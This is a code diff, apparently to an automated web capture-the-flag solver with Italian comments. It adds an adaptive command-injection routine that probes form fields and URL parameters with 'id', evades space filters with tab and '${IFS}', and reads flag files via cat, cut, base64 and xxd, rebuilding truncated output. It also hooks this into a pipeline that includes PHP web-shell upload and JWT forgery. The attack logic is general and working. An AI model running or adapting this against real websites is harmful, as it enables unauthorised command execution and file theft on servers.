@@ -1276,6 +1276,96 @@ def attack_inject(inv, got):
     return got
 
 
+def _maybe_decode(s):
+    """Se l'output sembra base64 o hex, prova a decodificarlo a testo (per leggere la
+    flag quando il tool di lettura la restituisce codificata, es. base64/xxd)."""
+    s = (s or "").strip()
+    out = ""
+    if len(s) >= 8 and re.fullmatch(r'[A-Za-z0-9+/=\s]+', s):
+        try:
+            out += base64.b64decode(re.sub(r'\s', '', s) + "===").decode("utf-8", "replace")
+        except Exception:
+            pass
+    if len(s) >= 8 and re.fullmatch(r'[0-9a-fA-F\s]+', s):
+        try:
+            out += bytes.fromhex(re.sub(r'\s', '', s)).decode("utf-8", "replace")
+        except Exception:
+            pass
+    return out
+
+
+def attack_cmd_shell(start, inv, got):
+    """ESECUTORE DI COMANDI adattivo (riuso ATTIVO dei reperti): se un campo esegue
+    comandi, IMPARA dal target il separatore-spazio che passa (spazio/TAB/${IFS}), quale
+    tool di lettura funziona e se l'output e' TRONCATO, poi trova e LEGGE la flag anche a
+    FINESTRE ricomponendola. Generale: nessuna stringa/filtro/lunghezza hardcodata — tutto
+    dedotto dalle risposte di QUESTO sito. Lecito: e' lo script che prova, non un'IA."""
+    grab = _grab(got)
+    cap = [80]
+    SEPS = (" ", "\t", "${IFS}", "$IFS$9")
+    PATHS = ("/flag.txt", "/flag", "/flag.php", "flag.txt", "./flag.txt",
+             "/flag*", "/home/*/flag*", "/root/flag*", "/var/www/*flag*")
+    EXE = ("/getflag", "/readflag", "getflag", "readflag", "/flag")
+
+    targets = [("form", f, n) for f in inv["forms"]
+               for n, ty, _ in f["fields"] if ty in ("text", "search", "email", "")]
+    targets += [("param", bu, k) for (bu, k), _ in inv["params"].items()]
+
+    for kind, a, k in targets:
+        def run(payload):
+            if cap[0] <= 0:
+                raise _Budget()
+            cap[0] -= 1
+            if kind == "form":
+                data = {n: (payload if n == k else v) for n, ty, v in a["fields"]
+                        if ty not in ("submit", "button", "reset", "image", "file")}
+                _, _, bb, _ = _submit(a, data, note="shell")
+            else:
+                _, _, bb, _ = http(a + "?" + urllib.parse.urlencode({k: payload}), note="shell")
+            return _strip_html(bb or "")
+
+        try:
+            if "uid=" not in run("id"):              # il campo esegue comandi?
+                continue
+            sep = next((s for s in SEPS if re.search(r'\d', run(f"id{s}-u"))), " ")  # separatore-spazio
+            for e in EXE:                            # flag spesso in un eseguibile
+                grab(run(e), f"shell {e}")
+                if got:
+                    return got
+            flagpath = None                          # lettura diretta con vari tool
+            for tool in (f"cat{sep}{{p}}", f"cut{sep}-c1-4096{sep}{{p}}",
+                         f"base64{sep}{{p}}", f"xxd{sep}-p{sep}{{p}}"):
+                for p in PATHS:
+                    r = run(tool.format(p=p))
+                    grab(r, f"shell {p}")
+                    grab(_maybe_decode(r), f"shell dec {p}")
+                    if got:
+                        return got
+                    if "flag{" in r and "}" not in r:    # output TRONCATO: lo leggo a finestre
+                        flagpath = p
+                        break
+                if flagpath:
+                    break
+            if flagpath:
+                N = len(run(f"cut{sep}-c1-80{sep}{flagpath}").strip()) or 8
+                N = max(1, min(N, 60))
+                buf = ""
+                for aidx in range(1, 4000, N):
+                    piece = run(f"cut{sep}-c{aidx}-{aidx + N - 1}{sep}{flagpath}").strip()
+                    if not piece:
+                        break
+                    buf += piece[:N]
+                    grab(buf, "shell finestre")
+                    if got or "}" in piece:
+                        break
+                grab(buf, "shell finestre (completa)")
+        except _Budget:
+            return got
+        if got:
+            return got
+    return got
+
+
 def attack_jwt(start, got):
     """Cookie-JWT: forgia alg=none con i claim elevati."""
     grab = _grab(got)
@@ -2334,6 +2424,8 @@ def _auto_solve(start, inv, pages, got):
                      ("LFI / file disclosure (php://filter + traversal)",
                       lambda: attack_lfi(start, inv, got)),
                      ("command injection", lambda: attack_inject(inv, got)),
+                     ("shell adattiva: impara filtro/troncamento e legge la flag",
+                      lambda: attack_cmd_shell(start, inv, got)),
                      ("upload web shell PHP -> RCE", lambda: attack_upload(start, inv, got)),
                      ("PIN: invio di tutti i codici (campo singolo)",
                       lambda: attack_pin(start, inv, got)),
@@ -3200,6 +3292,9 @@ def _deep_analysis(start, pages, inv, got):
     statico/deterministico: nessuna IA. Puo' trovare la flag gia' leggendo il sorgente."""
     attack_source(start, pages, got)                 # legge + puo' pescare la flag
     if got:
+        return got
+    attack_cmd_shell(start, inv, got)                # RIUSO ATTIVO: se un campo esegue
+    if got:                                          # comandi, impara il filtro e legge la flag
         return got
     if SRC_FOUND:
         print("\n  [1] SORGENTE LETTO — righe che contano (dalla piu' utile):")
